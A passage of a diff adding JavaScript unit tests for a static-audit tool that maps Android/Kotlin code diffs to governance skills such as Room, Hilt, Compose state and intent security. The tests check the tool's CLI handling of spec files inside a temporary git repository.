+      "diff --git a/gradle/libs.versions.toml b/gradle/libs.versions.toml",
+      "+++ b/gradle/libs.versions.toml",
+      "@@ -1,0 +1,1 @@",
+      '+room = "2.7.0"',
+      "diff --git a/settings.gradle.kts b/settings.gradle.kts",
+      "+++ b/settings.gradle.kts",
+      "@@ -1,0 +1,1 @@",
+      '+include(":feature:home")',
+      "diff --git a/app/src/test/kotlin/MainViewModelTest.kt b/app/src/test/kotlin/MainViewModelTest.kt",
+      "new file mode 100644",
+      "+++ b/app/src/test/kotlin/MainViewModelTest.kt",
+      "@@ -0,0 +1,1 @@",
+      "+class MainViewModelTest"
+    ].join("\n");
+
+    const detected = detectTriggeredSkillsFromDiff(parseUnifiedDiff(fullDiff));
+    assert.deepEqual(detected, [
+      "adaptive",
+      "android-intent-security",
+      "compose-modifier-and-layout-style",
+      "compose-navigation-architecture",
+      "compose-side-effects",
+      "compose-state-authoring",
+      "compose-state-hoisting",
+      "dependency-manager",
+      "design-system-governance",
+      "edge-to-edge",
+      "hilt",
+      "kotlin-coroutines-structured-concurrency",
+      "kotlin-flow-state-event-modeling",
+      "module-architecture-governance",
+      "repository-pattern-governance",
+      "room-schema-governance",
+      "testing-setup",
+      "viewmodel-architecture-governance"
+    ]);
+
+    // Non-Composable file + comment-only lines (//, KDoc, block, XML) + settings.gradle.kts without include/project must NOT false-positive
+    const cleanNonComposeDiff = [
+      "diff --git a/domain/src/main/kotlin/Helper.kt b/domain/src/main/kotlin/Helper.kt",
+      "new file mode 100644",
+      "+++ b/domain/src/main/kotlin/Helper.kt",
+      "@@ -0,0 +1,8 @@",
+      "+// @Entity @HiltViewModel LaunchedEffect",
+      "+/** Uses @Dao and RoomDatabase in docs */",
+      "+ * @Binds ViewModel() StateFlow",
+      "+val url = \"https://example.com\" // @Provides",
+      "+fun remember(x: Int) = Box(x)",
+      "+class ModifierHelper(val modifier: Modifier)",
+      "+",
+      "diff --git a/app/src/main/res/layout/sample.xml b/app/src/main/res/layout/sample.xml",
+      "+++ b/app/src/main/res/layout/sample.xml",
+      "@@ -1,0 +1,3 @@",
+      "+<!--",
+      "+  android:exported=\"true\" PendingIntent",
+      "+-->",
+      "diff --git a/build.gradle.kts b/build.gradle.kts",
+      "+++ b/build.gradle.kts",
+      "@@ -1,0 +1,1 @@",
+      '+println("unrelated")'
+    ].join("\n");
+    assert.deepEqual(detectTriggeredSkillsFromDiff(parseUnifiedDiff(cleanNonComposeDiff)), []);
+
+    // Canonical Nav3/adaptive, WindowInsetsRulers, and trailing-lambda Column { ... }
+    const modernComposeDiff = [
+      "diff --git a/app/src/main/kotlin/AdaptivePane.kt b/app/src/main/kotlin/AdaptivePane.kt",
+      "new file mode 100644",
+      "+++ b/app/src/main/kotlin/AdaptivePane.kt",
+      "@@ -0,0 +1,8 @@",
+      "+@Composable",
+      "+fun AdaptivePane() {",
+      "+    Column {",
+      "+        val strategy = ListDetailSceneStrategy()",
+      "+        val cols = GridCells.Adaptive(200.dp)",
+      "+        val r = WindowInsetsRulers.Ime",
+      "+    }",
+      "+}"
+    ].join("\n");
+    assert.deepEqual(detectTriggeredSkillsFromDiff(parseUnifiedDiff(modernComposeDiff)), [
+      "adaptive",
+      "compose-modifier-and-layout-style",
+      "edge-to-edge"
+    ]);
+
+    // Fix #5: Generic type arguments on mutableStateOf/ListOf/MapOf trigger compose-state-authoring
+    const genericStateDiff = [
+      "diff --git a/app/src/main/kotlin/StateHolders.kt b/app/src/main/kotlin/StateHolders.kt",
+      "new file mode 100644",
+      "+++ b/app/src/main/kotlin/StateHolders.kt",
+      "@@ -0,0 +1,3 @@",
+      "+val label = mutableStateOf<String?>(null)",
+      "+val items = mutableStateListOf<String>()",
+      "+val cache = mutableStateMapOf<Key, ViewState>()"
+    ].join("\n");
+    assert.deepEqual(detectTriggeredSkillsFromDiff(parseUnifiedDiff(genericStateDiff)), [
+      "compose-state-authoring"
+    ]);
+
+    // Fix #6: Body-only SQL edit inside existing Migration(1, 2) triggers room-schema-governance via roomMigrationChanged
+    const existingMigrationContent = [
+      "package com.demo.db",
+      "val MIGRATION_1_2 = object : Migration(1, 2) {",
+      "    override fun migrate(db: SupportSQLiteDatabase) {",
+      "        db.execSQL(\"UPDATE users SET active = 1\")",
+      "    }",
+      "}"
+    ].join("\n");
+    const migrationBodyEditDiff = [
+      "diff --git a/app/src/main/kotlin/Migrations.kt b/app/src/main/kotlin/Migrations.kt",
+      "--- a/app/src/main/kotlin/Migrations.kt",
+      "+++ b/app/src/main/kotlin/Migrations.kt",
+      "@@ -4,0 +4,1 @@",
+      "+        db.execSQL(\"UPDATE users SET active = 1\")"
+    ].join("\n");
+    const migrationAudit = auditDiff({
+      entries: parseUnifiedDiff(migrationBodyEditDiff),
+      readFile: () => existingMigrationContent,
+      requiredSkills: []
+    });
+    assert.equal(migrationAudit.manifest.roomMigrationChanged, true);
+    assert.ok(migrationAudit.triggeredSkills.includes("room-schema-governance"));
+    assert.ok(migrationAudit.undeclaredSkills.includes("room-schema-governance"));
+
+    // End-to-end CLI `--spec` advisory tests (always exit 0 for skill advisories)
+    const tmpRepo = fs.mkdtempSync(path.join(os.tmpdir(), "aaf-spec-routing-"));
+    const git = (args) =>
+      execFileSync("git", args, {
+        cwd: tmpRepo,
+        encoding: "utf8",
+        stdio: ["ignore", "pipe", "pipe"]
+      }).trim();
+
+    try {
+      git(["init", "-b", "feature/routing"]);
+      git(["config", "user.email", "test@foundation.local"]);
+      git(["config", "user.name", "Foundation Test"]);
+      fs.writeFileSync(path.join(tmpRepo, "README.md"), "base\n", "utf8");
+      git(["add", "."]);
+      git(["commit", "-m", "chore: base"]);
+
+      fs.mkdirSync(path.join(tmpRepo, "app/src/main/kotlin"), { recursive: true });
+      fs.mkdirSync(path.join(tmpRepo, "docs/features/routing"), { recursive: true });
+      fs.writeFileSync(
+        path.join(tmpRepo, "app/src/main/kotlin/SampleEntity.kt"),
+        "package com.demo\n@Entity\ndata class SampleEntity(val id: Int)\n",
+        "utf8"
+      );
+      fs.writeFileSync(
+        path.join(tmpRepo, "app/src/main/AndroidManifest.xml"),
+        "<manifest><application><activity android:name=\".Main\" android:exported=\"false\" /></application></manifest>\n",
+        "utf8"
+      );
+      git(["add", "app/"]);
+
+      // 1. Complete spec -> no UNDECLARED_DIFF_SKILLS, exit 0
+      const completeSpecPath = path.join(tmpRepo, "docs/features/routing/spec-complete.md");
+      fs.writeFileSync(
+        completeSpecPath,
+        "# Spec\n## Required Skills\n- `room-schema-governance` — entity\n- `android-intent-security` — manifest\n",
+        "utf8"
+      );
+      const completeRun = spawnSync(
+        process.execPath,
+        [STATIC_AUDIT_SCRIPT, "--base", "feature/routing", "--cwd", tmpRepo, "--spec", completeSpecPath, "--json"],
+        { encoding: "utf8" }
+      );
+      assert.equal(completeRun.status, 0, `Complete spec must exit 0: ${completeRun.stderr}`);
+      const completeJson = JSON.parse(completeRun.stdout);
+      assert.deepEqual(completeJson.triggeredSkills, ["android-intent-security", "room-schema-governance"]);
+      assert.deepEqual(completeJson.undeclaredSkills, []);
+
+      // 2. Incomplete spec missing both skills -> UNDECLARED_DIFF_SKILLS reported, exit 0
+      const missingSpecPath = path.join(tmpRepo, "docs/features/routing/spec-missing.md");
+      fs.writeFileSync(
+        missingSpecPath,
+        "# Spec\n## Required Skills\n- `hilt` — extra declared skill is a no-op\n",
+        "utf8"
+      );
+      const missingRunText = spawnSync(
+        process.execPath,
+        [STATIC_AUDIT_SCRIPT, "--base", "feature/routing", "--cwd", tmpRepo, "--spec", missingSpecPath],
+        { encoding: "utf8" }
+      );
+      assert.equal(missingRunText.status, 0, "UNDECLARED_DIFF_SKILLS must be non-blocking (exit 0)");
+      assert.ok(missingRunText.stdout.includes("TRIGGERED_DIFF_SKILLS=android-intent-security,room-schema-governance"));
+      assert.ok(missingRunText.stdout.includes("UNDECLARED_DIFF_SKILLS=android-intent-security,room-schema-governance"));
+
+      // 3. Without --spec -> emits TRIGGERED_DIFF_SKILLS and zero UNDECLARED_DIFF_SKILLS, exit 0
+      const noSpecRun = spawnSync(
+        process.execPath,
+        [STATIC_AUDIT_SCRIPT, "--base", "feature/routing", "--cwd", tmpRepo, "--json"],
+        { encoding: "utf8" }
+      );
+      assert.equal(noSpecRun.status, 0);
+      const noSpecJson = JSON.parse(noSpecRun.stdout);
+      assert.deepEqual(noSpecJson.triggeredSkills, ["android-intent-security", "room-schema-governance"]);
+      assert.deepEqual(noSpecJson.undeclaredSkills, []);
+
+      // 4. Legacy spec without ## Required Skills -> graceful fallback (exit 0 + advisory)
+      const legacySpecPath = path.join(tmpRepo, "docs/features/routing/spec-legacy.md");
+      fs.writeFileSync(legacySpecPath, "# Legacy Spec\n## 1. Goal\nAdd entity and manifest entry.\n", "utf8");
+      const legacyRun = spawnSync(
+        process.execPath,
+        [STATIC_AUDIT_SCRIPT, "--base", "feature/routing", "--cwd", tmpRepo, "--spec", legacySpecPath, "--json"],
+        { encoding: "utf8" }
+      );
+      assert.equal(legacyRun.status, 0);
+      const legacyJson = JSON.parse(legacyRun.stdout);
+      assert.deepEqual(legacyJson.triggeredSkills, ["android-intent-security", "room-schema-governance"]);
+      assert.deepEqual(legacyJson.undeclaredSkills, ["android-intent-security", "room-schema-governance"]);
+
+      // 5. Non-existent --spec path -> graceful fallback (exit 0, no error, no UNDECLARED_DIFF_SKILLS)
+      const missingFileRun = spawnSync(
+        process.execPath,
+        [STATIC_AUDIT_SCRIPT, "--base", "feature/routing", "--cwd", tmpRepo, "--spec", "docs/does-not-exist.md", "--json"],
+        { encoding: "utf8" }
+      );
+      assert.equal(missingFileRun.status, 0);
+      const missingFileJson = JSON.parse(missingFileRun.stdout);
+      assert.deepEqual(missingFileJson.triggeredSkills, ["android-intent-security", "room-schema-governance"]);
+      assert.deepEqual(missingFileJson.undeclaredSkills, []);
+    } finally {
+      fs.rmSync(tmpRepo, { recursive: true, force: true });
+    }
   });
 });
